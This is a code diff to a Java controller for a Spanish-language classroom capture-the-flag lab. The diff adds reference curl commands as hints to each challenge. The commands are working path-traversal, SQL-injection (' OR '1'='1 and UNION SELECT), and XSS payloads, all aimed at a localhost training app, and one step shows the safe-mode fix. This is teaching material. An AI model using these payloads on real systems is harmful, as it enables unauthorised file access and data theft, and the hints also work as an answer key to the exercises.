@@ -64,7 +64,8 @@ public class CtfController {
                     "Por qué funciona: concatenar rutas sin Path.normalize() ni startsWith() permite subir niveles con '../'.",
                     List.of(
                             "Pista 1: En Linux, '../' sube un directorio padre.",
-                            "Pista 2: Desde /storage/public/, sube un nivel y apunta a confidential/flag.txt."
+                            "Pista 2: Desde /storage/public/, sube un nivel y apunta a confidential/flag.txt.",
+                            "Pista 3 (Comando de referencia): curl -s \"http://localhost:8080/api/files/download?filename=../confidential/flag.txt&mode=vuln\""
                     ),
                     "curl -s \"http://localhost:8080/api/files/download?filename=../confidential/flag.txt&mode=vuln\"",
                     "file",
@@ -76,19 +77,21 @@ public class CtfController {
                     "Por qué importa: un Path Traversal expone archivos de configuración, respaldos y credenciales fuera del root web.",
                     List.of(
                             "Pista 1: Usa el mismo endpoint /api/files/download en mode=vuln.",
-                            "Pista 2: Cambia el nombre del archivo a ../confidential/ctf_day3_audit.txt."
+                            "Pista 2: Cambia el nombre del archivo a ../confidential/ctf_day3_audit.txt.",
+                            "Pista 3 (Comando de referencia): curl -s \"http://localhost:8080/api/files/download?filename=../confidential/ctf_day3_audit.txt&mode=vuln\""
                     ),
                     "curl -s \"http://localhost:8080/api/files/download?filename=../confidential/ctf_day3_audit.txt&mode=vuln\"",
                     "file",
-                    "Pista hacia el Paso 3: Los registros internos revelan que /api/users/search?username= concatena SQL directamente. Fuerza un Auth Bypass booleano."
+                    "Pista hacia el Paso 3: Los registros internos revelan que el acceso /api/users/search y el login /api/users/login concatenan SQL directamente. Fuerza un Auth Bypass booleano."
             ),
             new ChainStep(
                     3, "m2-red", "PASO 3 // Bypass de Autenticación SQLi", "CWE-89", 100,
-                    "Explota la concatenación SQL en /api/users/search para volcar toda la tabla 'users' y capturar la bandera.",
-                    "Por qué funciona: una comilla simple cierra el literal SQL y 'OR 1=1' vuelve verdadera la cláusula WHERE para todas las filas.",
+                    "Explota la concatenación SQL en el Login (/api/users/login) o Buscador (/api/users/search) para capturar la bandera de Auth Bypass.",
+                    "Por qué funciona: una comilla simple cierra el literal SQL y 'OR 1=1' vuelve verdadera la cláusula WHERE.",
                     List.of(
-                            "Pista 1: Cierra la comilla simple de username='...' e inyecta un operador lógico OR.",
-                            "Pista 2: Prueba el payload clásico: ' OR '1'='1"
+                            "Pista 1: Cierra la comilla simple e inyecta un operador lógico OR.",
+                            "Pista 2: Prueba el payload clásico ' OR '1'='1 en /api/users/search o en la pestaña de Login.",
+                            "Pista 3 (Comando de referencia): curl -s \"http://localhost:8080/api/users/search?username=%27%20OR%20%271%27%3D%271&mode=vuln\""
                     ),
                     "curl -s \"http://localhost:8080/api/users/search?username=%27%20OR%20%271%27%3D%271&mode=vuln\"",
                     "sql",
@@ -100,7 +103,8 @@ public class CtfController {
                     "Por qué funciona: UNION une dos SELECT con igual cantidad de columnas, exponiendo tablas distintas a la consultada originalmente.",
                     List.of(
                             "Pista 1: audit_secrets tiene 4 columnas; agrega una 5ta columna literal (ej. 'x') para igualar las 5 de users.",
-                            "Pista 2: ' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--"
+                            "Pista 2: ' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--",
+                            "Pista 3 (Comando de referencia): curl -s --get --data-urlencode \"username=' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--\" \"http://localhost:8080/api/users/search?mode=vuln\""
                     ),
                     "curl -s --get --data-urlencode \"username=' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--\" \"http://localhost:8080/api/users/search?mode=vuln\"",
                     "sql",
@@ -112,7 +116,8 @@ public class CtfController {
                     "Por qué funciona: sin codificación contextual ni CSP, el navegador interpreta tu entrada como código ejecutable.",
                     List.of(
                             "Pista 1: Envía una etiqueta como <img src=x onerror=\"alert('XSS')\"> o <script>...",
-                            "Pista 2: Revisa las cabeceras de respuesta HTTP (X-PurpleTeam-Red-Flag)."
+                            "Pista 2: Revisa las cabeceras de respuesta HTTP (X-PurpleTeam-Red-Flag).",
+                            "Pista 3 (Comando de referencia): curl -i --get --data-urlencode \"name=<img src=x onerror=alert(1)>\" \"http://localhost:8080/api/profile/greet?mode=vuln\""
                     ),
                     "curl -i --get --data-urlencode \"name=<img src=x onerror=alert(1)>\" \"http://localhost:8080/api/profile/greet?mode=vuln\"",
                     "xss",
@@ -124,7 +129,8 @@ public class CtfController {
                     "Por qué funciona: Path.normalize() resuelve los '../' y startsWith(baseDir) rechaza cualquier ruta fuera de /public/ con HTTP 403.",
                     List.of(
                             "Pista 1: Cambia el parámetro mode=vuln por mode=safe en /api/files/download.",
-                            "Pista 2: Solicita ../confidential/flag.txt con mode=safe."
+                            "Pista 2: Solicita ../confidential/flag.txt con mode=safe.",
+                            "Pista 3 (Comando de referencia): curl -i \"http://localhost:8080/api/files/download?filename=../confidential/flag.txt&mode=safe\""
                     ),
                     "curl -i \"http://localhost:8080/api/files/download?filename=../confidential/flag.txt&mode=safe\"",
                     "file-safe",
@@ -307,9 +313,43 @@ public class CtfController {
                 "sessionId", p.getSessionId(),
                 "alias", p.getAlias(),
                 "workstation", p.getWorkstation(),
+                "customAlias", p.isCustomAlias(),
                 "points", p.getTotalPoints(),
-                "solvedChallenges", p.getSolvedChallengeIds()
+                "solvedChallenges", p.getSolvedChallengeIds(),
+                "resetEpoch", classroomState.getResetEpoch()
         ));
+    }
+
+    @GetMapping("/me")
+    public ResponseEntity<Map<String, Object>> getParticipantProfile(
+            @RequestParam(value = "sessionId", required = false) String sessionId,
+            @RequestHeader(value = "X-Lab-Session", required = false) String headerSessionId) {
+
+        String effective = (sessionId != null && !sessionId.isBlank()) ? sessionId : headerSessionId;
+        Optional<Participant> found = classroomState.findParticipant(effective);
+        if (found.isEmpty()) {
+            return ResponseEntity.ok(Map.of(
+                    "registered", false,
+                    "customAlias", false,
+                    "points", 0,
+                    "solvedChallenges", List.of(),
+                    "passedQuizzes", List.of(),
+                    "resetEpoch", classroomState.getResetEpoch()
+            ));
+        }
+
+        Participant p = found.get();
+        Map<String, Object> profile = new LinkedHashMap<>();
+        profile.put("registered", true);
+        profile.put("customAlias", p.isCustomAlias());
+        profile.put("sessionId", p.getSessionId());
+        profile.put("alias", p.getAlias());
+        profile.put("workstation", p.getWorkstation());
+        profile.put("points", p.getTotalPoints());
+        profile.put("solvedChallenges", new ArrayList<>(p.getSolvedChallengeIds()));
+        profile.put("passedQuizzes", new ArrayList<>(p.getPassedQuizzes()));
+        profile.put("resetEpoch", classroomState.getResetEpoch());
+        return ResponseEntity.ok(profile);
     }
 
     @GetMapping("/leaderboard")
@@ -473,7 +513,6 @@ public class CtfController {
                 item.put("briefing", s.briefing());
                 item.put("didacticNote", s.didacticNote());
                 item.put("conceptualHints", s.conceptualHints());
-                item.put("suggestedCurl", s.suggestedCurl());
                 item.put("endpointType", s.endpointType());
             } else {
                 item.put("status", "LOCKED");
